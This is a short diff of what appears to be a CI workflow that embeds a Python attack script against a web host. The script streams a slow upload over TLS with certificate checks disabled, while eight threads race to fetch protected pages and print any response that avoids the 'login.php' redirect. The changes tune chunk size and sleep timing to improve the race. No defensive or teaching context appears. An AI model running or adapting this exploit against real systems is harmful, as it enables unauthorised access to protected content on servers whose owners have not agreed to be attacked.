@@ -28,9 +28,9 @@ jobs:
             try:
               ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
               so=ctx.wrap_socket(socket.create_connection((HOST,443),timeout=20),server_hostname=HOST)
-              so.sendall(hdr+pre); chunk=b'R'*(30*1024); sent=0
+              so.sendall(hdr+pre); chunk=b'R'*(90*1024); sent=0
               while sent<flen:
-                n=min(len(chunk),flen-sent); so.sendall(chunk[:n]); sent+=n; time.sleep(1.0)
+                n=min(len(chunk),flen-sent); so.sendall(chunk[:n]); sent+=n; time.sleep(0.25)
               so.sendall(tail)
               try: print('UPLOAD_RESP',repr(so.recv(2048)[:1000]),flush=True)
               except Exception as e: print('UPLOAD_ERR',repr(e),flush=True)
@@ -44,7 +44,7 @@ jobs:
                 if r.status_code!=302 or r.headers.get('location')!='login.php':
                   print('FOUND',idx,r.status_code,r.headers.get('location'),len(r.content),repr(r.text[:6000]),flush=True); found.set(); return
               except Exception: counts['ERR']+=1
-          up=threading.Thread(target=upload); up.start(); time.sleep(1.2)
+          up=threading.Thread(target=upload); up.start(); time.sleep(0.7)
           with concurrent.futures.ThreadPoolExecutor(max_workers=8) as ex:
             fs=[ex.submit(poll,i) for i in range(8)]
             while up.is_alive() and not found.wait(0.5): pass
